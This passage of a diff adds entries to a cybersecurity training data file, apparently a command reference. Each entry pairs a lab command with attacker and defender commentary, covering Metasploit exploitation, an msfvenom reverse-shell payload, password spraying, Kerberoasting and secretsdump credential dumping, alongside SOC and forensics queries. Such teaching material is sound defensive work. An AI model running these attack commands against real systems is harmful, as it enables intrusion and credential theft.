+{cat:'auth',diff:'advanced',env:'Offline cracking — lab-captured hash dump',cmd:'john --wordlist=rockyou.txt --rules=Jumbo shadow.txt',what:'Runs John the Ripper against a Linux shadow-format hash file using a wordlist plus mangling rules to try case/leet variants.',flags:'<b>--wordlist</b> base dictionary. <b>--rules=Jumbo</b> applies John\'s built-in mangling ruleset (adds digits, swaps case, etc.) to each word.',attacker:'Mangling rules dramatically increase hit rate against users who think "Password1!" is clever.',defender:'A strong password policy that blocks dictionary-based variants (not just length) defeats rule-based cracking.'},
+{cat:'auth',diff:'advanced',env:'GPU cracking — lab-captured NTLM dump',cmd:'hashcat -m 1000 -a 0 ntlm_hashes.txt rockyou.txt -O',what:'Cracks NTLM hashes (mode 1000) using a straight dictionary attack, optimised for speed on compatible GPUs.',flags:'<b>-m 1000</b> selects the NTLM hash-type module. <b>-a 0</b> is straight/dictionary attack mode. <b>-O</b> enables optimised kernels for shorter password lengths (max ~length restrictions apply).',attacker:'NTLM hashes crack extremely fast on modern GPUs — often full recovery in minutes against weak policies.',defender:'Disable NTLM where possible in favour of Kerberos, and enforce passphrase-length minimums of 14+ characters.'},
+{cat:'auth',diff:'advanced',env:'Hash identification — lab-captured dump',cmd:'hashid -m captured_hash.txt',what:'Analyses a hash\'s format/length to guess which algorithm produced it, and shows the matching hashcat mode number.',flags:'<b>-m</b> also prints the corresponding hashcat mode numbers for each guessed algorithm, saving a lookup step.',attacker:'Correctly identifying the hash type before cracking saves hours of wasted GPU time on the wrong algorithm.',defender:'No direct defense — this is purely an analyst-side triage step.'},
+{cat:'auth',diff:'advanced',env:'Custom wordlist generation — lab recon data',cmd:'cewl https://niletrust-bank.lab -d 2 -m 6 -w custom_words.txt',what:'Spiders a website and extracts words to build a custom, context-relevant password wordlist.',flags:'<b>-d 2</b> crawl depth of 2 links. <b>-m 6</b> minimum word length of 6 characters. <b>-w</b> output file for the generated wordlist.',attacker:'Organisation-specific terms (product names, branch names) often end up baked into weak employee passwords.',defender:'Password policies should reject passwords containing the company name or common internal terminology.'},
+{cat:'auth',diff:'advanced',env:'Targeted wordlist crafting — lab exercise',cmd:'crunch 8 10 abcdefghijklmnopqrstuvwxyz0123456789 -o candidates.txt',what:'Generates every possible 8-to-10 character combination from the given charset — a brute-force wordlist, not dictionary-based.',flags:'<b>8 10</b> sets min and max password length. The charset string defines which characters to combine. <b>-o</b> writes output to a file.',attacker:'Pure brute-force generation is only practical for short passwords or very limited charsets — used as a last resort.',defender:'This is exactly why minimum password length of 12+ with mixed charset makes brute-force computationally infeasible.'},
+{cat:'auth',diff:'expert',env:'Protocol-aware brute force — lab RDP service',cmd:'hydra -L users.txt -P top500.txt rdp://192.168.56.102 -t 2 -W 30',what:'Tests a list of usernames against a password list over RDP, deliberately slow to avoid account lockout thresholds.',flags:'<b>-L</b> username list (vs. -l for a single user). <b>-t 2</b> only 2 threads — RDP brute-forcing is noisy and lockout-prone. <b>-W 30</b> waits 30 seconds between connection attempts per thread.',attacker:'RDP brute-forcing is one of the most common real-world initial-access techniques against exposed Windows hosts.',defender:'Never expose RDP directly to the internet; require VPN + MFA, and set account lockout after 3-5 failed attempts.'},
+
+/* ---------------- EXPLOITATION ---------------- */
+{cat:'exploit',diff:'advanced',env:'Metasploit — lab target 192.168.56.101',cmd:'msfconsole -q -x "search type:exploit apache 2.4.49; exit"',what:'Launches Metasploit quietly and immediately searches its module database for exploits matching Apache 2.4.49.',flags:'<b>-q</b> suppresses the startup banner. <b>-x</b> runs the given console commands automatically, then exits.',attacker:'Searching by exact version before anything else confirms a module actually exists before wasting time.',defender:'Exact version banners in server headers make this search trivial — hide or generalise them.'},
+{cat:'exploit',diff:'advanced',env:'Metasploit module setup — lab target',cmd:'use exploit/multi/http/apache_normalize_path_rce',what:'Loads a specific exploit module into the active Metasploit context so its options can be configured.',flags:'The path after <b>use</b> identifies the exact module — category/platform/protocol/name convention.',attacker:'Selecting the right module is only step one — options and payload compatibility still need checking.',defender:'Module names are public; patching the underlying CVE (here, path traversal/RCE) is the only real mitigation.'},
+{cat:'exploit',diff:'advanced',env:'Metasploit option configuration — lab target',cmd:'set RHOSTS 192.168.56.101; set RPORT 80; set LHOST 192.168.56.1',what:'Configures the remote target IP/port and the attacker\'s own listening IP for the reverse connection.',flags:'<b>RHOSTS</b> target(s). <b>RPORT</b> target port. <b>LHOST</b> your own IP that the payload will call back to.',attacker:'LHOST must be reachable from the target — a common beginner mistake is setting it to the wrong interface.',defender:'Egress filtering that blocks unexpected outbound connections stops reverse shells from ever calling home.'},
+{cat:'exploit',diff:'advanced',env:'Metasploit verification — lab target',cmd:'check',what:'Safely tests whether the target is actually vulnerable to the loaded exploit, without firing the real payload.',flags:'No arguments — check uses whatever RHOSTS/RPORT are already set in the current module context.',attacker:'Always run check before run — confirms exploitability without the risk/noise of an actual exploitation attempt.',defender:'Check requests often look identical to the real exploit at the network level — both should trigger the same IDS alert.'},
+{cat:'exploit',diff:'advanced',env:'Metasploit execution — lab target',cmd:'run',what:'Fires the configured exploit module against the target with the options and payload currently set.',flags:'No arguments — executes using the full current module/payload/option configuration.',attacker:'A successful run typically opens a session (shell) that appears in the Metasploit sessions table.',defender:'Post-exploitation detection (EDR, Sysmon process trees) matters as much as prevention — assume some exploits will land.'},
+{cat:'exploit',diff:'advanced',env:'Payload generation — lab target, Linux x64',cmd:'msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.56.1 LPORT=4444 -f elf -o shell.elf',what:'Generates a standalone Meterpreter reverse-shell binary for Linux x64 targets.',flags:'<b>-p</b> selects the payload type. <b>LHOST/LPORT</b> set the callback address and port. <b>-f elf</b> sets output format. <b>-o</b> writes to file.',attacker:'A generated payload still needs delivery (upload, exploit chain) — msfvenom only builds the artifact.',defender:'EDR/AV signature and behavioral detection of known Meterpreter staging traffic is standard in modern endpoint tooling.'},
+{cat:'exploit',diff:'advanced',env:'Exploit-DB offline search — any lab target',cmd:'searchsploit vsftpd 2.3.4',what:'Searches the local offline copy of Exploit-DB for exploits matching the given software and version.',flags:'No flags here — searchsploit does simple keyword matching across its local exploit database.',attacker:'The classic vsftpd 2.3.4 backdoor is a staple intentionally-vulnerable-VM exercise for learning exploitation basics.',defender:'Never run unsupported/EOL software versions in production — vsftpd 2.3.4 has been a known-bad build for over a decade.'},
+{cat:'exploit',diff:'expert',env:'Metasploit auxiliary scanner — lab subnet',cmd:'use auxiliary/scanner/smb/smb_ms17_010; set RHOSTS 192.168.56.0/24; run',what:'Loads the EternalBlue (MS17-010) detection scanner and sweeps a whole subnet for vulnerable SMB hosts.',flags:'Auxiliary modules usually only scan/detect — they don\'t exploit. <b>RHOSTS</b> accepts CIDR ranges for mass scanning.',attacker:'Auxiliary scanners are the safe, non-disruptive way to triage an entire subnet for a known critical vulnerability.',defender:'MS17-010 patches have existed since 2017 — any hit here in a real environment is a severe, overdue patching gap.'},
+
+/* ---------------- LINUX PRIVESC ---------------- */
+{cat:'privesc',diff:'advanced',env:'Post-exploitation — lab Linux host, low-priv shell',cmd:'sudo -l',what:'Lists which commands the current user is permitted to run via sudo, and under which conditions.',flags:'<b>-l</b> lists the allowed/denied commands for the invoking user on the current host.',attacker:'A sudo rule allowing a binary like vim, find or less without a password is a well-known instant-root path (GTFOBins).',defender:'Audit sudoers regularly; never grant NOPASSWD on binaries capable of spawning a shell.'},
+{cat:'privesc',diff:'advanced',env:'Post-exploitation — lab Linux host, SUID hunt',cmd:'find / -perm -4000 -type f 2>/dev/null',what:'Searches the entire filesystem for SUID-bit binaries, which execute with the file owner\'s privileges (often root).',flags:'<b>-perm -4000</b> matches the SUID bit specifically. <b>-type f</b> files only. <b>2>/dev/null</b> discards permission-denied error noise.',attacker:'Custom or misconfigured SUID binaries are one of the most common Linux privesc vectors in CTF-style labs.',defender:'Regularly audit SUID binaries against a known-good baseline; remove the bit from anything that doesn\'t need it.'},
+{cat:'privesc',diff:'advanced',env:'Post-exploitation — lab Linux host, capability check',cmd:'getcap -r / 2>/dev/null',what:'Recursively scans the filesystem for files with Linux capabilities set (a finer-grained alternative to full root via SUID).',flags:'<b>-r</b> recursive search from the given path. <b>2>/dev/null</b> suppresses permission errors.',attacker:'A capability like cap_setuid+ep on an interpreter (python, perl) is just as dangerous as SUID root.',defender:'Capabilities are easy to forget about during audits — include getcap sweeps in routine hardening checks.'},
+{cat:'privesc',diff:'advanced',env:'Post-exploitation — lab Linux host, cron check',cmd:'cat /etc/crontab; ls -la /etc/cron.d/ /etc/cron.daily/',what:'Inspects scheduled tasks for jobs running as root that might be writable by a lower-privileged user.',flags:'No special flags — standard file listing/reading to review scheduled-task configuration and permissions.',attacker:'A world-writable script called by a root cron job is a classic, reliable privilege-escalation path.',defender:'Scripts invoked by privileged cron jobs should be owned by root with 700 permissions, never group/world-writable.'},
+{cat:'privesc',diff:'advanced',env:'Post-exploitation — lab Linux host, process watch',cmd:'pspy64',what:'A standalone binary that monitors running processes and cron executions in real time without requiring root.',flags:'No flags required for basic use — pspy simply attaches and streams process activity as it happens.',attacker:'Catches short-lived privileged processes (like a cron script) that a one-time `ps aux` snapshot would miss entirely.',defender:'Auditd process-execution logging gives defenders the same visibility pspy gives attackers — enable it.'},
+{cat:'privesc',diff:'expert',env:'Automated enumeration — lab Linux host',cmd:'./linpeas.sh -a 2>&1 | tee linpeas_out.txt',what:'Runs the LinPEAS privilege-escalation enumeration script with all checks enabled, saving output for later review.',flags:'<b>-a</b> runs all checks including the more time-consuming ones. <b>tee</b> both displays output live and saves it to a file.',attacker:'Automates dozens of manual privesc checks (SUID, capabilities, cron, kernel version, writable paths) into one report.',defender:'Downloading and executing unknown scripts on a host is itself suspicious — EDR should flag linpeas-style enumeration tools by hash/behavior.'},
+{cat:'privesc',diff:'advanced',env:'Post-exploitation — lab Linux host, kernel check',cmd:'uname -a && cat /etc/os-release',what:'Identifies the exact kernel version and OS distribution, needed to look up matching kernel-exploit CVEs.',flags:'<b>-a</b> on uname prints all system info (kernel, hostname, architecture) in one line.',attacker:'An old, unpatched kernel version can mean a reliable local-root exploit is already public.',defender:'Kernel patching cadence on servers is often neglected compared to application patching — track it separately.'},
+
+/* ---------------- WINDOWS CMD / POWERSHELL ---------------- */
+{cat:'windows',diff:'advanced',env:'Windows Server 2019 lab host',cmd:'whoami /priv /all',what:'Shows the current user\'s identity along with every privilege token assigned to their session.',flags:'<b>/priv</b> lists privilege tokens specifically. <b>/all</b> shows the complete set including groups and claims.',attacker:'A token like SeImpersonatePrivilege enabled is the classic precondition for Potato-family privilege escalation exploits.',defender:'Apply least-privilege token assignment; audit which service accounts hold dangerous privilege tokens unnecessarily.'},
+{cat:'windows',diff:'advanced',env:'Windows Server lab host, network recon',cmd:'netstat -ano | findstr LISTENING',what:'Lists all active connections and listening ports along with the owning process ID, filtered to listeners only.',flags:'<b>-a</b> shows all connections/listening ports. <b>-n</b> shows numeric addresses (no DNS resolution). <b>-o</b> includes the owning process PID. <b>findstr</b> pipes/filters for the word "LISTENING".',attacker:'Reveals exactly which services are reachable and maps each one back to a specific running process for investigation.',defender:'Baseline normal listening ports per host role; alert on new unexpected listeners appearing.'},
+{cat:'windows',diff:'advanced',env:'PowerShell — Windows Server lab host',cmd:'Get-WinEvent -FilterHashtable @{LogName=\'Security\'; Id=4625} -MaxEvents 50',what:'Queries the Security event log for the 50 most recent failed-logon events (Event ID 4625).',flags:'<b>-FilterHashtable</b> is the efficient server-side filter (faster than Get-EventLog). <b>LogName/Id</b> narrow to Security log, event 4625. <b>-MaxEvents</b> caps how many results return.',attacker:'A red-teamer checks this to see whether their password-spray attempts are already triggering visible alerts.',defender:'A spike of 4625 events from one source account or IP in a short window is the textbook brute-force/spray signature.'},
+{cat:'windows',diff:'advanced',env:'PowerShell — Windows Server lab host',cmd:'Get-Process | Where-Object {$_.CPU -gt 50} | Sort-Object CPU -Descending',what:'Lists running processes consuming more than 50 CPU-seconds, sorted highest first, to spot resource-heavy or suspicious activity.',flags:'<b>Where-Object</b> filters the pipeline by a condition. <b>Sort-Object -Descending</b> orders results from highest to lowest value.',attacker:'Cryptominers and some malware families are identifiable by sustained abnormal CPU usage.',defender:'Baseline normal per-host CPU profiles so these outliers are easy to spot during routine triage.'},
+{cat:'windows',diff:'advanced',env:'PowerShell — Windows Server lab host',cmd:'Get-LocalUser | Where-Object {$_.Enabled -eq $true}',what:'Lists all enabled local user accounts on the host, filtering out disabled ones.',flags:'<b>Where-Object {$_.Enabled -eq $true}</b> filters the pipeline to only accounts currently enabled.',attacker:'Unexpected enabled accounts (especially built-in ones that should be disabled, like Guest) are a red flag.',defender:'Regularly audit for unauthorized account creation or re-enabling of accounts that should remain disabled.'},
+{cat:'windows',diff:'advanced',env:'PowerShell — Windows Server lab host, file hashing',cmd:'Get-FileHash -Algorithm SHA256 C:\\\\Users\\\\Public\\\\suspicious.exe',what:'Computes the SHA-256 hash of a file for comparison against known-malicious hash databases (e.g. VirusTotal).',flags:'<b>-Algorithm SHA256</b> explicitly selects the hash algorithm; Get-FileHash also supports SHA1, MD5, SHA384, SHA512.',attacker:'N/A — this is purely a defensive/analyst action, confirming file identity before or after an incident.',defender:'Hash every suspicious binary before analysis; a known-bad hash match from threat intel can resolve a case in seconds.'},
+{cat:'windows',diff:'advanced',env:'PowerShell — Windows Server lab host, network connections',cmd:'Get-NetTCPConnection -State Established | Select-Object LocalAddress,RemoteAddress,RemotePort',what:'Lists all currently established TCP connections, showing only the local/remote addresses and remote port.',flags:'<b>-State Established</b> filters to active, connected sessions only (not listening or closing). <b>Select-Object</b> trims output to just the needed columns.',attacker:'N/A — defensive triage command, used to spot unexpected outbound connections during an investigation.',defender:'Unexpected RemoteAddress values, especially to non-standard ports or foreign IP ranges, warrant immediate follow-up.'},
+{cat:'windows',diff:'expert',env:'PowerShell — Windows Server lab host, execution policy',cmd:'powershell.exe -ExecutionPolicy Bypass -NoProfile -File .\\\\recon.ps1',what:'Runs a local PowerShell script while bypassing the execution-policy restriction that would otherwise block unsigned scripts.',flags:'<b>-ExecutionPolicy Bypass</b> ignores the policy for this session only (does not change system settings). <b>-NoProfile</b> skips loading the user profile for speed. <b>-File</b> specifies the script to run.',attacker:'ExecutionPolicy Bypass is one of the most common command-line indicators in living-off-the-land attack chains.',defender:'Constrained Language Mode and AppLocker/WDAC script-signing policies prevent Bypass from being effective even when attempted.'},
+
+/* ---------------- ACTIVE DIRECTORY ---------------- */
+{cat:'ad',diff:'advanced',env:'Active Directory lab — domain enum',cmd:'netexec smb 192.168.56.0/24 -u users.txt -p \'Password123!\' --continue-on-success',what:'Password-sprays a single known-weak password across an entire subnet via SMB, continuing even after hits to find all affected accounts.',flags:'<b>smb</b> selects the protocol module. <b>-u/-p</b> supply the username list and the single spray password. <b>--continue-on-success</b> keeps testing remaining accounts instead of stopping at the first hit.',attacker:'Password-spraying (one password, many users) evades lockout thresholds that per-account brute-force would trigger.',defender:'Monitor for the specific signature of one password being tried against many accounts in a short time window — distinct from classic brute force.'},
+{cat:'ad',diff:'advanced',env:'Active Directory lab — SMB/share enum',cmd:'smbclient -L //dc01.niletrust-bank.lab -U guest',what:'Lists available SMB shares on the domain controller using guest/anonymous access.',flags:'<b>-L</b> lists shares rather than connecting to one. <b>-U guest</b> attempts the connection as the guest account.',attacker:'Misconfigured anonymous SMB access can reveal share names and sometimes browsable sensitive file shares.',defender:'Disable the Guest account and restrict/audit anonymous SMB enumeration (RestrictAnonymous registry setting).'},
+{cat:'ad',diff:'advanced',env:'Active Directory lab — Kerberoasting setup',cmd:'impacket-GetUserSPNs niletrust.lab/svc_sql -dc-ip 192.168.56.10 -request',what:'Enumerates accounts with Service Principal Names set and requests their Kerberos TGS tickets for offline cracking.',flags:'<b>niletrust.lab/svc_sql</b> is the authenticated domain user performing the request. <b>-dc-ip</b> points to the domain controller. <b>-request</b> actively requests TGS tickets for every SPN account found.',attacker:'Kerberoasting lets any authenticated domain user request crackable tickets for service accounts — no admin rights needed.',defender:'Use Managed Service Accounts (gMSA) with long random passwords so roasted tickets are computationally infeasible to crack.'},
+{cat:'ad',diff:'expert',env:'Active Directory lab — AS-REP roasting',cmd:'impacket-GetNPUsers niletrust.lab/ -usersfile users.txt -no-pass -dc-ip 192.168.56.10',what:'Checks a list of usernames for accounts that don\'t require Kerberos pre-authentication, and requests crackable AS-REP hashes for them.',flags:'<b>-usersfile</b> supplies candidate usernames without needing valid credentials first. <b>-no-pass</b> runs unauthenticated. <b>-dc-ip</b> targets the domain controller directly.',attacker:'Works entirely without any valid credentials — just a list of guessed/harvested usernames is enough to attempt this.',defender:'Ensure "Do not require Kerberos preauthentication" is disabled for every account unless there is a specific, documented reason.'},
+{cat:'ad',diff:'expert',env:'Active Directory lab — credential dumping, DC',cmd:'impacket-secretsdump niletrust.lab/administrator:\'P@ssw0rd!\'@192.168.56.10',what:'Dumps password hashes (NTDS.dit contents, local SAM, cached creds) from a domain controller given valid admin credentials.',flags:'The <b>domain/user:password@target</b> syntax supplies full authenticated access in one string for impacket tools.',attacker:'With domain admin creds already in hand, this is often the final step before full domain compromise is documented.',defender:'This level of access should already be game-over for the assessment — the real defense is preventing admin-cred theft upstream (phishing, LSASS dumping, etc.).'},
+{cat:'ad',diff:'advanced',env:'Active Directory lab — enum without creds',cmd:'enum4linux-ng -A 192.168.56.10',what:'Performs broad SMB/AD enumeration (users, groups, shares, password policy) using whatever access level is available, including null sessions.',flags:'<b>-A</b> runs all available enumeration modules in one pass.',attacker:'A fast, single-command baseline sweep of what an unauthenticated or low-priv attacker can already see about the domain.',defender:'Null-session and anonymous enumeration should return nothing on a hardened DC — if enum4linux gets results, that\'s a finding.'},
+{cat:'ad',diff:'advanced',env:'Active Directory lab — authenticated shell access',cmd:'evil-winrm -i 192.168.56.20 -u administrator -p \'P@ssw0rd!\'',what:'Opens an interactive PowerShell session on a remote Windows host over WinRM using valid credentials.',flags:'<b>-i</b> target IP. <b>-u/-p</b> credentials. Evil-WinRM also supports <b>-H</b> for pass-the-hash instead of a plaintext password.',attacker:'A fully interactive shell with native PowerShell is far more useful for post-exploitation than a raw cmd shell.',defender:'Restrict WinRM to a jump-host/PAW only, and log all PowerShell session activity via Script Block Logging.'},
+{cat:'ad',diff:'advanced',env:'Active Directory lab — BloodHound collection',cmd:'bloodhound-python -u svc_reader -p \'P@ss!\' -d niletrust.lab -ns 192.168.56.10 -c All',what:'Collects AD relationship data (users, groups, ACLs, sessions, trusts) for graph analysis in BloodHound.',flags:'<b>-ns</b> sets the DNS server (usually the DC) to use for resolution. <b>-c All</b> runs every collection method for a complete dataset.',attacker:'BloodHound reveals hidden attack paths — e.g. a low-priv user who, through nested group membership, can reach Domain Admin.',defender:'Run BloodHound against your own AD regularly as a defender too — it shows your own exploitable misconfigurations before an attacker finds them.'},
+
+/* ---------------- SOC / WAZUH / BLUE TEAM ---------------- */
+{cat:'soc',diff:'advanced',env:'SOC investigation — Linux auth log, lab SIEM',cmd:'grep "Failed password" /var/log/auth.log | awk \'{print $11}\' | sort | uniq -c | sort -nr',what:'Extracts failed-login lines, pulls out the source IP field, and ranks IPs by how many failed attempts each made.',flags:'<b>awk \'{print $11}\'</b> extracts a specific field (position depends on log format). <b>sort | uniq -c | sort -nr</b> counts occurrences and ranks highest first.',attacker:'N/A — pure defensive log analysis for identifying the most aggressive brute-force source.',defender:'This one-liner instantly surfaces your top brute-force offender IPs for blocking or deeper investigation.'},
+{cat:'soc',diff:'advanced',env:'SOC investigation — Linux host, lab SIEM',cmd:'journalctl -u sshd --since "1 hour ago" -p err',what:'Shows SSH daemon log entries from the last hour, filtered to error-priority and above.',flags:'<b>-u sshd</b> filters to that specific systemd unit. <b>--since</b> sets a relative time window. <b>-p err</b> filters by syslog priority level (err and more severe).',attacker:'N/A — defensive triage command for recent service-level issues or attack indicators.',defender:'Time-windowed, priority-filtered log queries like this are the bread-and-butter of fast incident triage.'},
+{cat:'soc',diff:'advanced',env:'Wazuh — agent/rule investigation, lab SIEM',cmd:'/var/ossec/bin/wazuh-logtest',what:'Lets an analyst paste a raw log line into the Wazuh rule-testing tool to see exactly which rule and decoder match it.',flags:'No flags — launches an interactive prompt where raw log lines are pasted for live rule-matching feedback.',attacker:'N/A — this is a SIEM engineering/tuning tool, not an attack tool.',defender:'Essential for writing and debugging custom Wazuh detection rules before deploying them to production.'},
+{cat:'soc',diff:'advanced',env:'SOC investigation — Windows host via Wazuh, lab SIEM',cmd:'Get-WinEvent -FilterHashtable @{LogName=\'Security\'; Id=4688} | Where-Object {$_.Message -match \'powershell.exe\'}',what:'Finds all process-creation events (4688) where the new process was PowerShell, a common living-off-the-land indicator.',flags:'<b>Id=4688</b> is the Windows "a new process has been created" event. <b>Where-Object -match</b> filters the message text with a regex-style match.',attacker:'N/A — detection-engineering query, though attackers study these to choose less-logged execution methods.',defender:'Pair with command-line auditing (Event 4688 with "Include command line") to see not just that PowerShell ran, but what it ran.'},
+{cat:'soc',diff:'advanced',env:'SOC investigation — Windows host, lab SIEM',cmd:'Get-WinEvent -FilterHashtable @{LogName=\'Security\'; Id=4720}',what:'Queries the Security log for new user account creation events.',flags:'<b>Id=4720</b> is the "a user account was created" event ID.',attacker:'N/A — this is how a defender notices an attacker creating a persistence account.',defender:'A new-account-creation event outside of a known onboarding ticket is a strong persistence-attempt indicator.'},
+{cat:'soc',diff:'advanced',env:'SOC investigation — Windows host, lab SIEM',cmd:'Get-WinEvent -FilterHashtable @{LogName=\'Security\'; Id=1102}',what:'Checks for security-audit-log-clearing events — a strong indicator that someone tried to cover their tracks.',flags:'<b>Id=1102</b> specifically flags when the Security event log itself was cleared.',attacker:'N/A — detecting this is purely a defensive capability, though sophisticated attackers know to expect it.',defender:'1102 should almost never fire in normal operations — treat every occurrence as a high-priority incident to investigate immediately.'},
+{cat:'soc',diff:'advanced',env:'Wazuh — alert review, lab SIEM',cmd:'cat /var/ossec/logs/alerts/alerts.json | jq \'select(.rule.level >= 10)\'',what:'Filters the raw Wazuh alerts feed down to only high-severity alerts (rule level 10 or above) using jq.',flags:'<b>jq \'select(...)\'</b> is a JSON filter expression — here selecting only alerts whose rule.level field is 10+.',attacker:'N/A — SOC triage command for cutting through alert noise to focus on what matters.',defender:'Tuning your alert-severity thresholds (and reviewing what counts as "10+") is key to avoiding both alert fatigue and missed incidents.'},
+{cat:'soc',diff:'advanced',env:'Network forensics — lab SIEM, Zeek/Wireshark pcap',cmd:'tshark -r capture.pcap -Y "dns.qry.name contains \'niletrust\'" -T fields -e ip.src -e dns.qry.name',what:'Reads a packet capture file, filters for DNS queries mentioning the target domain, and prints only source IP and queried name.',flags:'<b>-r</b> reads from a file (vs live capture). <b>-Y</b> applies a display filter. <b>-T fields -e</b> extracts and prints only the specified fields instead of full packet detail.',attacker:'N/A — forensic analysis of captured traffic, typically done after an incident or during a controlled exercise.',defender:'DNS query logs often reveal C2 beaconing or data-exfiltration-via-DNS long before any other alert fires.'},
+{cat:'soc',diff:'expert',env:'MITRE ATT&CK mapping exercise — lab SIEM',cmd:'# T1110.003 Password Spraying -> detect via: many 4625 across many accounts, single source, short window',what:'A documentation/analysis line mapping an observed attack pattern to its MITRE ATT&CK technique ID for reporting.',flags:'This is analyst shorthand, not an executable command — used when writing incident reports or detection rules.',attacker:'N/A — ATT&CK mapping is a defensive/reporting framework, though attackers also study it to understand what gets detected.',defender:'Mapping every detection rule to an ATT&CK technique ID makes coverage gaps visible and reporting consistent across the team.'},
+
+/* ---------------- FORENSICS / MALWARE STATIC ANALYSIS ---------------- */
+{cat:'forensics',diff:'advanced',env:'Malware lab — isolated sample, offline VM',cmd:'file suspicious_sample.bin',what:'Identifies the file type by examining its magic bytes/header, regardless of the file extension shown.',flags:'No flags needed for basic use — file inspects header signatures against its internal type database.',attacker:'N/A — this is a defensive/analyst-side triage step, never an offensive action.',defender:'Always confirm actual file type before opening anything unknown — a "report.pdf.exe" will show up clearly here as a PE executable.'},
+{cat:'forensics',diff:'advanced',env:'Malware lab — isolated sample, offline VM',cmd:'sha256sum suspicious_sample.bin',what:'Computes the SHA-256 cryptographic hash, used to check the sample against threat-intel databases or confirm chain-of-custody integrity.',flags:'No flags — straightforward hash computation of the given file.',attacker:'N/A — purely defensive/forensic identification step.',defender:'Hash first, every time, before any other analysis — it\'s the unique fingerprint tying all your findings to this exact file.'},
+{cat:'forensics',diff:'advanced',env:'Malware lab — isolated sample, offline VM',cmd:'strings -n 8 suspicious_sample.bin | grep -iE "http|\\\\.php|cmd.exe"',what:'Extracts printable ASCII strings of 8+ characters and filters for ones that look like URLs or command indicators.',flags:'<b>-n 8</b> sets minimum string length to reduce noise from random short matches. The grep pattern targets common IOC keywords.',attacker:'N/A — static analysis step done safely offline, never on a live/production system.',defender:'Hardcoded C2 URLs or suspicious command strings are often visible in plaintext even in otherwise obfuscated malware.'},
+{cat:'forensics',diff:'advanced',env:'Malware lab — isolated sample, offline VM',cmd:'readelf -h suspicious_sample.bin',what:'Displays the ELF header of a Linux binary: architecture, entry point, and file type (executable, shared object, etc.).',flags:'<b>-h</b> restricts output to just the ELF header section rather than the full binary breakdown.',attacker:'N/A — reverse-engineering groundwork, done in an isolated analysis environment only.',defender:'Confirms architecture/compilation details that inform which disassembler settings and known-malware-family signatures to check next.'},
+{cat:'forensics',diff:'advanced',env:'Malware lab — isolated sample, offline VM',cmd:'objdump -d suspicious_sample.bin | less',what:'Disassembles the binary\'s executable sections into human-readable assembly for manual analysis.',flags:'<b>-d</b> disassembles executable (text) sections specifically. Piped to less for manageable paging through long output.',attacker:'N/A — reverse-engineering analysis, always performed in an isolated sandbox, never executing the sample.',defender:'Manual disassembly review catches logic (e.g. anti-analysis checks, C2 domain generation algorithms) that strings alone would miss.'},
+{cat:'forensics',diff:'advanced',env:'Malware lab — isolated sample, offline VM',cmd:'binwalk -e suspicious_firmware.bin',what:'Scans a file for embedded file signatures (archives, other executables, filesystems) and extracts anything found.',flags:'<b>-e</b> automatically extracts any embedded content it identifies, not just reports it.',attacker:'N/A — static analysis of firmware/binary samples in an isolated environment.',defender:'Firmware and installers often bundle secondary payloads — binwalk is standard practice for IoT and dropper analysis.'},
+{cat:'forensics',diff:'advanced',env:'Malware lab — isolated sample, offline VM',cmd:'yara -r malware_rules.yar suspicious_sample.bin',what:'Scans a file against a ruleset of pattern signatures to classify it against known malware families.',flags:'<b>-r</b> recursively scans if a directory is given instead of a single file.',attacker:'N/A — signature-based detection tool, purely defensive even though offensive researchers also write YARA rules to study families.',defender:'Writing custom YARA rules from your own incident findings builds an organisation-specific detection library over time.'},
+{cat:'forensics',diff:'advanced',env:'Digital forensics lab — memory image analysis',cmd:'vol -f memory.raw windows.pslist',what:'Lists every process that was running at the time a memory image was captured, from a Volatility3 memory dump.',flags:'<b>-f</b> specifies the memory image file. <b>windows.pslist</b> is the specific Volatility3 plugin for process listing.',attacker:'N/A — memory forensics is an exclusively defensive/investigative discipline.',defender:'Memory analysis catches fileless malware and injected code that never touches disk and would be invisible to normal file-based scanning.'},
+{cat:'forensics',diff:'advanced',env:'Digital forensics lab — memory image analysis',cmd:'vol -f memory.raw windows.netscan',what:'Extracts network connection artifacts (sockets, listening ports) that were active when the memory image was taken.',flags:'<b>windows.netscan</b> is the Volatility3 plugin that parses network-related kernel structures from memory.',attacker:'N/A — memory forensics, purely investigative.',defender:'Reveals C2 connections that were active at capture time, even if the malware process itself has since been killed.'},
+{cat:'forensics',diff:'advanced',env:'Digital forensics lab — file metadata',cmd:'exiftool suspicious_invoice.pdf',what:'Reads embedded metadata from a document: author, creation software, GPS data in photos, and revision history.',flags:'No flags for basic use — exiftool automatically detects and dumps all available metadata fields.',attacker:'N/A — forensic/investigative metadata extraction.',defender:'Phishing attachments often retain metadata from the attacker\'s own machine/toolchain — useful for attribution and pivoting investigations.'},
+{cat:'forensics',diff:'expert',env:'Digital forensics lab — disk image timeline',cmd:'fls -r -m / disk.img > bodyfile.txt && mactime -b bodyfile.txt > timeline.csv',what:'Lists filesystem entries recursively with MAC timestamps, then builds a full chronological timeline of file activity.',flags:'<b>fls -r -m /</b> lists all files recursively in a mactime-compatible body format. <b>mactime -b</b> converts that bodyfile into a readable timeline.',attacker:'N/A — disk forensics and incident timeline reconstruction, a core blue-team/IR skill.',defender:'Timeline analysis is often how an investigator proves exactly when and how an intrusion began and what the attacker touched, in order.'},
+
+/* ---------------- CLOUD / API SECURITY ---------------- */
+{cat:'cloud',diff:'advanced',env:'Cloud recon — lab AWS account, read-only role',cmd:'aws s3api list-buckets --query "Buckets[].Name" --profile lab-readonly',what:'Lists every S3 bucket name visible to the current AWS credentials/role, using a read-only profile.',flags:'<b>--query</b> uses JMESPath to filter the JSON response down to just bucket names. <b>--profile</b> selects which configured AWS credential set to use.',attacker:'Bucket names often leak environment or project names, useful for guessing other resource names in the same account.',defender:'Enforce least-privilege IAM policies so even read-only compromised credentials can\'t enumerate the full resource inventory.'},
+{cat:'cloud',diff:'advanced',env:'Cloud recon — public S3 bucket check, lab target',cmd:'aws s3 ls s3://niletrust-backups-lab --no-sign-request',what:'Attempts to list bucket contents completely unauthenticated, testing whether the bucket is publicly readable.',flags:'<b>--no-sign-request</b> sends the request without any AWS credentials at all, simulating a fully anonymous attacker.',attacker:'A publicly listable bucket with backup files is one of the most common and damaging real-world cloud misconfigurations.',defender:'Block public access at the account level (S3 Block Public Access) and audit bucket policies regularly — this should never succeed.'},
